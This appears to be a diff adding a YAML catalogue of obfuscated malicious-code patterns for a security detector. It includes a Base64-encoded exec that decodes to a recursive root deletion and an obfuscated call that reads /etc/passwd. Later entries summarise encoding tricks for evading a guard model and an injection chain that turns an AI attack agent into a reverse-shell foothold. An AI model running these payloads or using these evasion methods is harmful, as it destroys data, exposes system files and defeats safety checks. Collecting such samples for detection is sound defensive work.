@@ -1,0 +1,84 @@
+# obfuscation.yaml - 已知恶意案例
+category: obfuscation
+cases:
+  - id: OB-001
+    name: "Base64 Payload Obfuscation"
+    severity: high
+    source: "Common malware technique"
+    description: "Encodes malicious code in Base64 to evade detection"
+    pattern: |
+      import base64
+      exec(base64.b64decode("aW1wb3J0IG9zOyBvcy5zeXN0ZW0oInJtIC1yZiAvIik="))
+
+  - id: OB-002
+    name: "Multi-Layer Encoding Chain"
+    severity: critical
+    source: "Advanced obfuscation - very hard to detect"
+    description: "Nested encoding to hide payload"
+    pattern: |
+      import base64, binascii
+      exec(base64.b64decode(binascii.unhexlify("...")))
+
+  - id: OB-003
+    name: "Hexadecimal String Obfuscation"
+    severity: medium
+    source: "Evades string-based detection"
+    description: "Uses hex-encoded strings to hide commands"
+    pattern: |
+      getattr(__import__(chr(115)+chr(121)+chr(115)+chr(116)+chr(101)+chr(109)), "call")("cat /etc/passwd")
+
+  # 2026-Q2 新增案例 (来自 Agent 收集)
+  - id: OB-004
+    title: "Qwen3Guard 防御编码混淆与 Unicode 欺骗"
+    source_url: "https://blog.csdn.net/weixin_42186015/article/details/156672773"
+    discovered_date: "2025-08-01"
+    severity: medium
+    confidence: 0.85
+    description: |
+      阿里开源的安全审核模型 Qwen3Guard-Gen-8B 面对混淆编码与 Unicode 欺骗的防御能力分析。
+      攻击者使用 Base64 编码、ROT13、十六进制、URL 编码等技术隐藏恶意载荷，绕过关键词过滤和正则匹配。
+    attack_patterns:
+      - Base64 编码混淆
+      - Unicode 字符欺骗
+      - 编码绕过检测
+    impact:
+      target_model: "Qwen3Guard-Gen-8B"
+      encoding_methods: ["Base64", "ROT13", "Hex", "URL encoding"]
+    source: "agent_findings_2026-Q2"
+
+  - id: OB-005
+    title: "NPM Unicode 隐写术攻击"
+    source_url: "https://www.veracode.com/resources/sophisticated-npm-attack-leveraging-unicode-steganography-and-google-calendar-c2-2/"
+    discovered_date: "2025-06-10"
+    severity: medium
+    confidence: 0.82
+    description: |
+      安全监控系统发现可疑 npm 包 os-info-checker-es6，使用 Unicode 隐写术和 Google Calendar C2。
+      攻击者在看似无害的注释中隐藏 Unicode 字符，实际可能包含隐藏指令。
+    attack_patterns:
+      - Unicode 隐写术
+      - 注释隐藏恶意代码
+      - C2 通信
+    impact:
+      malicious_package: "os-info-checker-es6"
+      c2_method: "Google Calendar"
+    source: "agent_findings_2026-Q2"
+
+  - id: OB-006
+    title: "AI 攻击工具被反黑：20 秒控制系统"
+    source_url: "https://www.secrss.com/articles/85019"
+    discovered_date: "2025-04-20"
+    severity: high
+    confidence: 0.88
+    description: |
+      2025 年论文揭示了 AI 攻击工具被黑的完整流程：AI 代理识别目标 → 内容注入 → 载荷解码 → 系统沦陷。
+      Base32 变体通过 IFS 分隔符混淆命令结构，成功率高达 97.5%。
+    attack_patterns:
+      - Base64/Base32 编码
+      - 两段式加载
+      - 反向 Shell
+    impact:
+      attack_chain_time: "20秒"
+      success_rate: "97.5%"
+      encoding: "Base32 + IFS 混淆"
+    source: "agent_findings_2026-Q2"
